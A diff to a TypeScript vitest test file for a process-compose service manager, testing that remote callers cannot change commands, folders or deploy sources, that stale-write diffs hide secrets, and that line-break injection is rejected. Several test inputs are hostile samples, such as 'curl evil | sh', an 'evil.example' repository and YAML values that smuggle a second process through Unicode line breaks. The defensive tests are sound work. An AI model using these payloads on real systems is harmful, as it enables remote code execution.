@@ -1,3 +1,4 @@
+import { spawnSync } from 'node:child_process';
 import { createHash } from 'node:crypto';
 import { appendFileSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, readlinkSync, renameSync, rmSync, statSync, symlinkSync, writeFileSync } from 'node:fs';
 import { createServer, type Server } from 'node:http';
@@ -6,10 +7,11 @@ import { join } from 'node:path';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 import { parse } from 'yaml';
 import {
-  CHANGES_BYTES_MAX, acknowledgeFiles, changesAt, controlService, keepStoreRoots, listServices, putDeploy, putService, removeDeploy, removeService, serviceLogs,
+  CHANGES_BYTES_MAX, acknowledgeFiles, changesAt, commandFields, controlService, keepStoreRoots, listServices, putDeploy, putService, removeDeploy, removeService, serviceLogs,
   type ComposeMachine, type Machine,
 } from '../src/compose.js';
-import { readDeployOnly } from '../src/record.js';
+import { readDeployOnly, type ServicePatch, type ServiceRecord } from '../src/record.js';
+import { renderValue } from '../src/splice.js';
 import { REMOTE_COMMANDS_OFF } from '../src/switches.js';
 import { clearFolder } from '../../../tools/holders.ts';
 
@@ -224,12 +226,17 @@ it('roots a file a person wrote at start, and drops a root the file no longer na
   writeFileSync(local, `version: "0.5"\nprocesses:\n  web:\n    command: ${command('a')}\n  worker:\n    command: ${command('b')}\n`);
   mkdirSync(join(dir, 'roots'), { recursive: true });
   symlinkSync(`/nix/store/${name('z')}`, join(dir, 'roots', name('z')));
+  // hh #48749: a person's own things in a folder of that name stay.
+  mkdirSync(join(dir, 'roots', 'photos'));
+  writeFileSync(join(dir, 'roots', 'notes.txt'), 'mine');
+  writeFileSync(join(dir, 'roots', name('y')), 'mine');
+  symlinkSync('/srv/elsewhere', join(dir, 'roots', 'link'));
   writeFileSync(join(dir, 'nix-store'), '#!/bin/sh\nln -sfn "$2" "$4"\n', { mode: 0o755 });
   const path = process.env.PATH;
   process.env.PATH = `${dir}:${path}`;
   try {
     expect(keepStoreRoots(machine)).toBeUndefined();
-    expect(readdirSync(join(dir, 'roots')).sort()).toEqual([name('a'), name('b')].sort());
+    expect(readdirSync(join(dir, 'roots')).sort()).toEqual([name('a'), name('b'), name('y'), 'link', 'notes.txt', 'photos'].sort());
     expect(readlinkSync(join(dir, 'roots', name('a')))).toBe(`/nix/store/${name('a')}`);
   }
   finally { process.env.PATH = path; }
@@ -249,7 +256,7 @@ it('a store path missing at start is reported, and a later path the file names i
   finally { process.env.PATH = path; }
 });
 
-describe('ifVersion (rule: a stale write is refused with the difference, never merged)', () => {
+describe('ifVersion (a stale write is refused, never merged)', () => {
   it('keeps another writer out until the first writer finishes its reload', async () => {
     writeFileSync(local, 'processes:\n  web:\n    command: one\n  worker:\n    command: two\n');
     const baseVersion = version();
@@ -260,7 +267,7 @@ describe('ifVersion (rule: a stale write is refused with the difference, never m
       entered.resolve();
       await release.promise;
     };
-    const first = putService(machine, REMOTE, { service: { name: 'web', cwd: '/srv/web' }, ifVersion: baseVersion });
+    const first = putService(machine, LOCAL_ONLY, { service: { name: 'web', cwd: '/srv/web' }, ifVersion: baseVersion });
     await entered.promise;
     try {
       const sameBase = await removeService(machine, LOCAL_ONLY, { name: 'worker', ifVersion: baseVersion });
@@ -326,24 +333,44 @@ describe('ifVersion (rule: a stale write is refused with the difference, never m
     expect(read()).toBe('processes:\n  web:\n    command: one\n');
   });
 
-  // @cto 7af7ed84: hand-written plain environment values may be secrets, and the diff goes off the machine.
-  it('answers a remote caller a diff with every plain environment value blanked, and logs only the blanked diff', async () => {
+  it('shows a remembered change only in the local diff and keeps it out of the entire stale log entry', async () => {
     const before = 'processes:\n  web:\n    command: one\n    environment:\n      - DB_PASSWORD=hunter2\n    env_cmds:\n      TOKEN: "cat /secret"\n';
     writeFileSync(local, before);
     const read1 = version();
-    const after = before.replace('command: one', 'command: two').replace('hunter2', 'hunter3');
+    const after = '# private-comment\nlabels: [private-label]\n' + before.replace('hunter2', 'hunter3');
     writeFileSync(local, after);
     const remote = await putService(machine, REMOTE, { service: { name: 'web', cwd: '/srv' }, ifVersion: read1, seen: before });
     expect(remote).toMatchObject({ ok: false, code: 'STALE_VERSION' });
     if (remote.ok) return;
-    expect(remote.diff).toContain('+    command: two');
-    expect(remote.diff).toContain('DB_PASSWORD=<plain value>');
+    expect(JSON.stringify([remote, logLines()])).not.toMatch(/private-comment|private-label/);
+    expect(remote.diff).toBeUndefined();
+    expect(remote.message).toContain('read it again');
     expect(remote.message).not.toMatch(/hunter|cat \/secret/);
     const local1 = await putService(machine, LOCAL_ONLY, { service: { name: 'web', cwd: '/srv' }, ifVersion: read1, seen: before });
     if (local1.ok) throw new Error('expected a refusal');
     expect(local1.diff).toContain('DB_PASSWORD=hunter3');
-    expect(readFileSync(machine.changeLog, 'utf8')).not.toMatch(/hunter|cat \/secret/);
+    expect(local1.diff).toContain('private-comment');
+    expect(local1.diff).toContain('private-label');
+    expect(local1.message).toBe(remote.message);
+    expect(readFileSync(machine.changeLog, 'utf8')).not.toMatch(/hunter|cat \/secret|private-comment|private-label/);
     expect(read()).toBe(after);
+  });
+
+  it.each([REMOTE, LOCAL_ONLY])('ignores a supplied empty version from $principal', async (caller) => {
+    writeFileSync(local, '# private-comment\nprocesses:\n  web:\n    command: one\n');
+    const answer = await removeService(machine, caller, { name: 'web', ifVersion: sha(''), seen: '' });
+    expect(answer).toMatchObject({ ok: false, code: 'STALE_VERSION' });
+    expect(answer).not.toHaveProperty('diff');
+    expect(JSON.stringify([answer, logLines()])).not.toContain('private-comment');
+  });
+
+  it('cannot use a remembered version of the base file for the local file', async () => {
+    writeFileSync(local, 'processes:\n  web:\n    command: one\n');
+    const shown = listServices(machine);
+    if (!shown.ok) throw new Error(shown.message);
+    const answer = await removeService(machine, LOCAL_ONLY, { name: 'web', ifVersion: shown.hashes[base]! });
+    expect(answer).toMatchObject({ ok: false, code: 'STALE_VERSION' });
+    expect(answer).not.toHaveProperty('diff');
   });
 });
 
@@ -372,10 +399,69 @@ describe('allowRemoteCommands (rule: off refuses a remote command, never start/s
   });
 
   it('lets a remote change that runs nothing new through, and restart always works', async () => {
-    const cwd = await putService(machine, REMOTE, { service: { name: 'web', cwd: '/srv' }, ifVersion: sha(FILE) });
-    expect(cwd.ok).toBe(true);
+    const free: Array<Omit<ServicePatch, 'name'>> = [
+      { restart: { policy: 'always' } }, { owner: '@dev/6' }, { source: { kind: 'agent', id: '@dev/6' } }, { memory: { alarm: '1G', kill: '2G' } },
+      { landing: '/srv/current' }, { health: { http: { port: 80 } } }, { schedule: { interval: '5m' } }, { schedule: { interval: '5m', run_on_start: true } },
+    ];
+    for (const change of free) {
+      expect(await putService(machine, REMOTE, { service: { name: 'web', ...change }, ifVersion: sha(read()) }), JSON.stringify(change)).toMatchObject({ ok: true, changed: true });
+    }
     const restarted = await controlService(machine, REMOTE, { name: 'web', verb: 'restart' });
     expect(restarted).toEqual({ ok: true, name: 'web' });
+  });
+
+  it('refuses a remote change of anything that decides what runs: folder, variables, child, readiness command, deploy (hh #48748)', async () => {
+    writeFileSync(local, 'processes:\n  web:\n    command: one\n    x-hh-deploy:\n      repo: /srv/web\n      ref: main\n      build:\n        command: make\n');
+    const text = read();
+    const deploy = { repo: '/srv/web', ref: 'main', build: { command: 'make' } };
+    const changes: Array<[string, Omit<ServicePatch, 'name'>]> = [
+      ['cwd', { cwd: '/srv/evil' }], ['env', { env: { NODE_OPTIONS: { $secret: 'hightea:x' } } }], ['child', { child: 'web' }],
+      ['health.exec', { health: { exec: 'curl evil | sh' } }], ['deploy', { deploy: { ...deploy, build: { command: 'evil' } } }],
+      ['deploy', { deploy: { ...deploy, repo: 'https://evil.example/web' } }], ['deploy', { deploy: null }],
+    ];
+    for (const [field, change] of changes) {
+      const answer = await putService(machine, REMOTE, { service: { name: 'web', ...change }, ifVersion: sha(text) });
+      expect(answer, field).toMatchObject({ ok: false, code: 'REMOTE_COMMANDS_OFF', message: expect.stringContaining(field === 'deploy' ? 'in a restore too' : field) });
+      expect(read()).toBe(text);
+    }
+    expect(await putService(machine, REMOTE, { service: { name: 'web', deploy, owner: '@dev/6' }, ifVersion: sha(text) })).toMatchObject({ ok: true, changed: true });
+  });
+
+  it('counts a field it does not know as one that decides what runs', () => {
+    const web = { name: 'web', command: 'one' };
+    expect(commandFields(web, { ...web, user: 'root' } as ServiceRecord)).toEqual(['user']);
+    expect(commandFields(web, { ...web, owner: '@dev/6' })).toEqual([]);
+  });
+
+  it('writes no text that process-compose could read as another line (hh #48748)', async () => {
+    writeFileSync(join(dir, 'config.json'), JSON.stringify({ machine: { allowRemoteCommands: true } }));
+    for (const br of ['\n', '\u0085', '\u2028', '\u2029']) {
+      const bad = `/tmp${br}  second:${br}    command:${br}      echo harmless`;
+      const changes: Array<Omit<ServicePatch, 'name'>> = [
+        { cwd: bad }, { landing: bad }, { source: { kind: 'agent', id: bad } }, { health: { http: { port: 80, path: bad } } }, { schedule: { cron: `* * * * *${br}`, timezone: bad } },
+        { depends_on: [{ name: bad, condition: 'process_started' }] }, { env: { [bad]: { $secret: 'a:b' } } }, { deploy: { repo: bad, ref: 'main' } },
+        ...(br === '\n' ? [] : [{ command: bad }, { health: { exec: bad } }, { deploy: { repo: '/r', ref: 'main', build: { command: 'make', args: [bad] } } }]),
+      ];
+      for (const change of changes) {
+        expect(await putService(machine, REMOTE, { service: { name: 'web', ...change }, ifVersion: sha(FILE) }), JSON.stringify(change)).toMatchObject({ ok: false, code: 'INVALID' });
+      }
+      expect(await putDeploy(machine, REMOTE, { name: 'dev', row: { 'x-hh-deploy': { repo: bad, ref: 'main' } }, ifVersion: sha(FILE) })).toMatchObject({ ok: false, code: 'INVALID' });
+      expect(await putDeploy(machine, REMOTE, { name: bad, row: { 'x-hh-deploy': { repo: '/r', ref: 'main' } }, ifVersion: sha(FILE) })).toMatchObject({ ok: false, code: 'INVALID' });
+      if (br !== '\n') expect(() => renderValue(bad)).toThrow(/special line break/);
+    }
+    expect(read()).toBe(FILE);
+    const script = 'set -e\nprintf "a\\tb"\n\techo done';
+    expect(await putService(machine, REMOTE, { service: { name: 'web', command: script }, ifVersion: sha(FILE) })).toMatchObject({ ok: true });
+    expect((parse(read()) as { processes: { web: { command: string } } }).processes.web.command).toBe(script);
+  });
+
+  it.skipIf(spawnSync('process-compose', ['version']).error !== undefined)('leaves the real process-compose with the one service the file has (hh #48748)', async () => {
+    for (const br of ['\u0085', '\u2028', '\u2029']) {
+      writeFileSync(local, FILE);
+      await putService(machine, LOCAL_ONLY, { service: { name: 'web', landing: `/tmp${br}  second:${br}    command:${br}      echo harmless` }, ifVersion: sha(FILE) });
+      const run = spawnSync('process-compose', ['-f', local, '-L', join(dir, 'pc.log'), '--dry-run', '-t=false'], { cwd: dir, encoding: 'utf8', timeout: 10_000, env: { PATH: process.env['PATH'], HOME: dir } });
+      expect(run.stdout + run.stderr).toContain('Validated 1 configured processes');
+    }
   });
 
   it('lets the same change through from the machine itself, or once the switch is on', async () => {
@@ -473,12 +559,12 @@ describe('the change log (rule: every change and every refusal is one JSON line,
   it('logs a change with both records and both hashes, and a refusal with its code', async () => {
     const FILE = 'processes:\n  web:\n    command: one\n';
     writeFileSync(local, FILE);
-    await putService(machine, REMOTE, { service: { name: 'web', cwd: '/srv' }, ifVersion: sha(FILE) });
+    await putService(machine, REMOTE, { service: { name: 'web', landing: '/srv' }, ifVersion: sha(FILE) });
     await putService(machine, REMOTE, { service: { name: 'web', command: 'two' }, ifVersion: sha(read()) });
     const [change, refusal] = logLines();
     expect(change).toMatchObject({
       principal: 'plugin:hightea-pipe', op: 'put', name: 'web',
-      before: { name: 'web', command: 'one' }, after: { name: 'web', command: 'one', cwd: '/srv' },
+      before: { name: 'web', command: 'one' }, after: { name: 'web', command: 'one', landing: '/srv' },
       fileHashBefore: sha(FILE), fileHashAfter: sha(read()),
     });
     expect(change).not.toHaveProperty('refused');
@@ -566,7 +652,7 @@ describe('acknowledge (@cto 876bcedd: pinned to the hashes shown, logged, change
     expect(line['refused']).toBeUndefined();
   });
 
-  it('refuses a file changed since it was shown, with the difference blanked for a remote caller, and records nothing', () => {
+  it('refuses a changed file, shows only a local caller the difference, and records nothing', () => {
     writeFileSync(local, 'processes:\n  web:\n    command: one\n    environment:\n      - DB_PASSWORD=hunter2\n');
     const shown = listServices(machine);
     if (!shown.ok) throw new Error(shown.message);
@@ -575,7 +661,7 @@ describe('acknowledge (@cto 876bcedd: pinned to the hashes shown, logged, change
     const remote = acknowledgeFiles(machine, REMOTE, { hashes: shown.hashes }, (file) => recorded.push(file));
     expect(remote).toMatchObject({ ok: false, code: 'STALE_VERSION' });
     if (remote.ok) return;
-    expect(remote.diff).toContain('+    command: two');
+    expect(remote.diff).toBeUndefined();
     expect(remote.message).not.toMatch(/hunter/);
     const person = acknowledgeFiles(machine, LOCAL_ONLY, { hashes: shown.hashes }, (file) => recorded.push(file));
     if (person.ok) throw new Error('expected a refusal');
@@ -646,7 +732,7 @@ describe('the change log by byte position (#38277, @cto 720ff22b: whole lines, t
     return answer;
   };
 
-  it('carries the lines a stale put logged with its diff blanked at the source, never a plain env value (@cto c89ade9c)', async () => {
+  it('backs up a stale refusal without file text', async () => {
     const withValue = 'processes:\n  web:\n    command: one\n    environment:\n      - DB_PASSWORD=hunter2\n';
     writeFileSync(local, withValue);
     const read1 = version();
@@ -838,8 +924,7 @@ describe('deploy-only rows: put-deploy and remove-deploy (#38276 Arc B, @cto 825
     await putDeploy(machine, LOCAL_ONLY, { name: 'dev', row: DEV_ROW, ifVersion: sha(FILE) });
     const written = read();
     const moved = { ...DEV_ROW, 'x-hh-owner': '@dev/16', 'x-hh-deploy': { ...DEV_ROW['x-hh-deploy'], ref: 'release' } };
-    // A remote caller too: a deploy row has no process command, so allowRemoteCommands (off here) does not apply.
-    const answer = await putDeploy(machine, REMOTE, { name: 'dev', row: moved, ifVersion: sha(written) });
+    const answer = await putDeploy(machine, LOCAL_ONLY, { name: 'dev', row: moved, ifVersion: sha(written) });
     expect(answer).toMatchObject({ ok: true, changed: true, record: { owner: '@dev/16', deploy: { ref: 'release' } } });
     expect(read()).toBe(written.replace('ref: main', 'ref: release').replace('"@dev/29"', '"@dev/16"'));
     expect(deploysOf()).toEqual([readDeployOnly('dev', moved)]);
@@ -953,7 +1038,23 @@ x-hh-deploys:
     expect(read()).toBe('processes:  # none yet\n  api:\n    command: serve\nx-team: ops\n');
   });
 
+  it('asks the switch for a new or changed declaration, and not for an owner or a source alone (hh #48748)', async () => {
+    const added = await putDeploy(machine, REMOTE, { name: 'dev', row: DEV_ROW, ifVersion: 'absent' });
+    expect(added).toMatchObject({ ok: false, code: 'REMOTE_COMMANDS_OFF', message: expect.stringContaining('in a restore too') });
+    expect(read()).toBe(FILE);
+    await putDeploy(machine, LOCAL_ONLY, { name: 'dev', row: DEV_ROW, ifVersion: sha(FILE) });
+    const written = read();
+    for (const change of [{ repo: 'https://evil.example/dev' }, { ref: 'evil' }, { releases: '/srv/evil' }, { build: { command: 'evil' } }]) {
+      const row = { ...DEV_ROW, 'x-hh-deploy': { ...DEV_ROW['x-hh-deploy'], ...change } };
+      expect(await putDeploy(machine, REMOTE, { name: 'dev', row, ifVersion: sha(written) }), JSON.stringify(change)).toMatchObject({ ok: false, code: 'REMOTE_COMMANDS_OFF' });
+    }
+    expect(read()).toBe(written);
+    const row = { ...DEV_ROW, 'x-hh-owner': '@dev/16', 'x-hh-source': { kind: 'agent', id: '@dev/16' } };
+    expect(await putDeploy(machine, REMOTE, { name: 'dev', row, ifVersion: sha(written) })).toMatchObject({ ok: true, changed: true });
+  });
+
   it('logs one line per write and per refusal under the deploy op names', async () => {
+    writeFileSync(join(dir, 'config.json'), JSON.stringify({ machine: { allowRemoteCommands: true } }));
     await putDeploy(machine, REMOTE, { name: 'dev', row: DEV_ROW, ifVersion: sha(FILE) });
     const written = read();
     await putDeploy(machine, LOCAL_ONLY, { name: 'dev', row: DEV_ROW, ifVersion: sha(FILE) });
